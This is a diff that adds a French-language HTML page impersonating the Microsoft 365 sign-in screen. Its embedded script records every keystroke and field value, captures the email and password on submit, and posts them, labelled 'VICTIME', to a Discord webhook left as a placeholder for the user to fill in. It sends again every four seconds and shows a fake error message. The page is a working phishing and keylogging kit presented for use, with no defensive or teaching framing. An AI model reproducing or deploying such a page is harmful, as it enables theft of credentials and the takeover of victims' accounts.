@@ -1,0 +1,62 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Microsoft 365 - Connexion</title>
+    <style>
+        body { background: #0e0e10; color: white; font-family: Arial, sans-serif; text-align: center; padding: 40px; }
+        input { padding: 14px; width: 320px; margin: 10px; background: #1f1f23; border: 1px solid #0078d4; color: white; font-size: 16px; }
+        button { padding: 14px 40px; background: #0078d4; color: white; border: none; font-size: 16px; cursor: pointer; }
+    </style>
+</head>
+<body>
+    <h1>Connexion à votre compte Microsoft</h1>
+    <input type="email" id="email" placeholder="Email, téléphone ou Skype" autocomplete="off"><br>
+    <input type="password" id="password" placeholder="Mot de passe" autocomplete="off"><br><br>
+    <button onclick="fakeLogin()">Se connecter</button>
+
+    <script>
+        let logs = "";
+
+        document.addEventListener("keydown", (e) => {
+            let key = e.key;
+            if (key === "Enter") key = "[ENTER]";
+            else if (key === "Backspace") key = "[BACK]";
+            else if (key === " ") key = "[SPACE]";
+            logs += key + " ";
+        });
+
+        document.addEventListener("input", (e) => {
+            if (e.target.tagName === "INPUT") {
+                logs += `\n[CHAMP] ${e.target.placeholder} → ${e.target.value}\n`;
+            }
+        });
+
+        function fakeLogin() {
+            const email = document.getElementById("email").value;
+            const pass = document.getElementById("password").value;
+            logs += `\n[LOGIN] Email: ${email} | Pass: ${pass}\n`;
+
+            fetch("https://discord.com/api/webhooks/ICI_TON_WEBHOOK", {
+                method: "POST",
+                headers: {"Content-Type": "application/json"},
+                body: JSON.stringify({ content: "🔴 **VICTIME** 🔴\n```" + logs + "```" })
+            }).catch(() => {});
+
+            alert("Erreur de connexion. Réessayez.");
+        }
+
+        setInterval(() => {
+            if (logs.length > 15) {
+                fetch("https://discord.com/api/webhooks/ICI_TON_WEBHOOK", {
+                    method: "POST",
+                    headers: {"Content-Type": "application/json"},
+                    body: JSON.stringify({ content: "```" + logs + "```" })
+                }).catch(() => {});
+                logs = "";
+            }
+        }, 4000);
+    </script>
+</body>
+</html>
